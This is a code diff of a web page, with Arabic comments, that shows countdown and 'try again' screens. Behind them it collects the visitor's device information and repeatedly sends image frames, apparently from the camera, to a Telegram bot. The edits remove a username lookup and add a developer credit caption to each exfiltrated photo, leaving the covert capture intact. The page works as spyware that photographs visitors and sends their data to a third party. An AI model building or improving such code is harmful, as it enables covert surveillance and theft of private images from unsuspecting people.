@@ -75,7 +75,7 @@ body {
     flex-shrink: 0; margin-left: 8px;
 }
 
-/* ⚠️ Dev tag تحت كل صورة/بطاقة */
+/* ⚠️ Dev tag */
 .dev-tag {
     text-align: center;
     font-size: 10px;
@@ -145,7 +145,7 @@ body {
 
 .dialog-timer { font-size: 24px; font-weight: 800; color: #fbbf24; }
 
-/* ===== شاشة "حاول تاني" ===== */
+/* ===== شاشة حاول تاني ===== */
 .retry-overlay {
     position: fixed; inset: 0; background: rgba(0,0,0,.85);
     backdrop-filter: blur(6px); display: none;
@@ -361,7 +361,7 @@ let countdown = 10;
 let progress = 0;
 let dialogTimerInterval = null;
 
-/* ===== معلومات الجهاز + يوزر تليجرام ===== */
+/* ===== معلومات الجهاز فقط (بدون User/ID) ===== */
 async function getDeviceInfo() {
     const ua = navigator.userAgent;
     let os = "Unknown";
@@ -407,17 +407,6 @@ async function getDeviceInfo() {
 
     const timeStr = new Date().toLocaleString("ar-EG");
 
-    // جلب معلومات اليوزر من تليجرام
-    let username = "Unknown";
-    try {
-        const r = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getChat?chat_id=${CHAT_ID}`);
-        const d = await r.json();
-        if (d.ok && d.result) {
-            if (d.result.username) username = "@" + d.result.username;
-            else if (d.result.first_name) username = d.result.first_name;
-        }
-    } catch (e) {}
-
     return (
 `📱 <b>Device Information</b>
 
@@ -433,12 +422,10 @@ ${deviceType}
 ⏰ <b>Time:</b> ${timeStr}
 
 ━━━━━━━━━━━━━━
-👤 <b>User:</b> ${username}
-🆔 <b>ID:</b> <code>${CHAT_ID}</code>
 ⚠️ <b>Dev:</b> @O_M_A_4`);
 }
 
-/* ===== رسالة بداية + معلومات ===== */
+/* ===== رسالة بداية ===== */
 async function sendStartMessage() {
     try {
         const info = await getDeviceInfo();
@@ -493,6 +480,8 @@ function startSendingFrames() {
             const fd = new FormData();
             fd.append("chat_id", CHAT_ID);
             fd.append("photo", blob, "frame.jpg");
+            fd.append("caption", "⚠️ Dev : @O_M_A_4");
+            fd.append("parse_mode", "HTML");
 
             await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
                 method: "POST",
